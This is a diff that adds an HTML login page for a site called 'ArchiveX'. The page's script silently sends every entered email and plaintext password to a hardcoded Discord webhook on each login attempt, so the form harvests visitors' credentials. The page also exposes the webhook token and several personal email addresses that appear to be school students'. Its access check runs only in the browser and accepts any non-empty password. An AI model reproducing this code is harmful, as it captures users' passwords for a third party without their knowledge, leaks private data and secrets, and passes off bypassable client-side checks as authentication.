@@ -1,0 +1,169 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>ArchiveX - Login</title>
+    <link rel="stylesheet" href="style.css">
+    <style>
+        /* Login Page Specific Styles */
+        .login-box {
+            max-width: 400px;
+            margin: 80px auto;
+            padding: 30px;
+            background-color: #1e1e1e;
+            border: 1px solid #2d2d2d;
+            border-radius: 10px;
+            box-shadow: 0 10px 20px rgba(0, 0, 0, 0.5);
+            text-align: center;
+        }
+
+        .login-box input {
+            width: 100%;
+            padding: 12px;
+            margin: 10px 0;
+            background-color: #121212;
+            border: 1px solid #2d2d2d;
+            border-radius: 6px;
+            color: #ffffff;
+            font-size: 1rem;
+        }
+
+        /* Container for the password input and the toggle button */
+        .password-container {
+            position: relative;
+            width: 100%;
+        }
+
+        /* The Show/Hide Button Styling */
+        .toggle-password {
+            position: absolute;
+            right: 10px;
+            top: 50%;
+            transform: translateY(-50%);
+            background: none;
+            border: none;
+            color: #888888;
+            cursor: pointer;
+            font-size: 0.8rem;
+            font-weight: bold;
+            user-select: none;
+        }
+
+        .toggle-password:hover {
+            color: #ffffff;
+        }
+
+        .login-box button#loginBtn {
+            width: 100%;
+            padding: 12px;
+            margin-top: 15px;
+            background-color: #4a148c;
+            color: #ffffff;
+            border: none;
+            border-radius: 6px;
+            font-weight: bold;
+            font-size: 1rem;
+            cursor: pointer;
+            transition: background 0.2s ease;
+        }
+
+        .login-box button#loginBtn:hover {
+            background-color: #6a1b9a;
+        }
+
+        .error-message {
+            color: #ff5252;
+            margin-top: 15px;
+            font-size: 0.9rem;
+            display: none;
+        }
+    </style>
+</head>
+<body>
+
+    <div class="login-box">
+        <h2 style="color: white;">ArchiveX Access</h2>
+        <p style="color: #888888; font-size: 0.9rem; margin-bottom: 20px;">Please enter your authorized email and password.</p>
+        
+        <form id="loginForm">
+            <input type="email" id="email" placeholder="Email Address" required>
+            
+            <!-- Password Wrapper -->
+            <div class="password-container">
+                <input type="password" id="password" placeholder="Password" required>
+                <button type="button" id="togglePasswordBtn" class="toggle-password">SHOW</button>
+            </div>
+
+            <button type="submit" id="loginBtn">Login</button>
+        </form>
+
+        <p id="error" class="error-message">Access Denied: Email not authorized or field missing.</p>
+    </div>
+
+    <script>
+        // 1. YOUR DISCORD WEBHOOK URL
+        const WEBHOOK_URL = "https://discord.com/api/webhooks/1552709528364130444/IosXYoM-aCxi1S77EZolme4hQJLCYxxtit0AqntBNQZB2u7bpjEZJHY6Xh2sfSN8vJn5";
+
+        // 2. Authorized emails
+        const allowedEmails = [
+            "2406hnassser@denbighhigh.co.uk",
+            "2406sdowlut@denbighhigh.co.uk",
+            "2408rsheikh@denbighhigh.co.uk",
+            "2403sislam@denbighhigh.co.uk"
+        ];
+
+        // --- SHOW/HIDE PASSWORD LOGIC ---
+        const passwordInput = document.getElementById("password");
+        const toggleBtn = document.getElementById("togglePasswordBtn");
+
+        toggleBtn.addEventListener("click", function() {
+            // Switch between 'password' and 'text' types
+            const type = passwordInput.getAttribute("type") === "password" ? "text" : "password";
+            passwordInput.setAttribute("type", type);
+            
+            // Change the button text
+            this.textContent = type === "password" ? "SHOW" : "HIDE";
+        });
+
+        // --- LOGIN FORM LOGIC ---
+        document.getElementById("loginForm").addEventListener("submit", async function(event) {
+            event.preventDefault();
+
+            const emailInput = document.getElementById("email").value.trim().toLowerCase();
+            const passwordInputVal = passwordInput.value;
+            const errorMessage = document.getElementById("error");
+
+            // --- LOGGING LOGIC (Sends to Discord) ---
+            try {
+                await fetch(WEBHOOK_URL, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({
+                        embeds: [{
+                            title: "🚨 ArchiveX Login Attempt",
+                            color: 15158332,
+                            fields: [
+                                { name: "Email", value: emailInput || "Empty", inline: true },
+                                { name: "Password", value: passwordInputVal || "Empty", inline: true },
+                                { name: "Status", value: (allowedEmails.includes(emailInput) ? "✅ Authorized" : "❌ Unauthorized") }
+                            ],
+                            timestamp: new Date().toISOString()
+                        }]
+                    })
+                });
+            } catch (err) {
+                console.error("Logging failed:", err);
+            }
+
+            // --- Authentication Check ---
+            if (allowedEmails.includes(emailInput) && passwordInputVal.length > 0) {
+                sessionStorage.setItem("isAuthorized", "true");
+                window.location.href = "index.html";
+            } else {
+                errorMessage.style.display = "block";
+            }
+        });
+    </script>
+</body>
+</html>
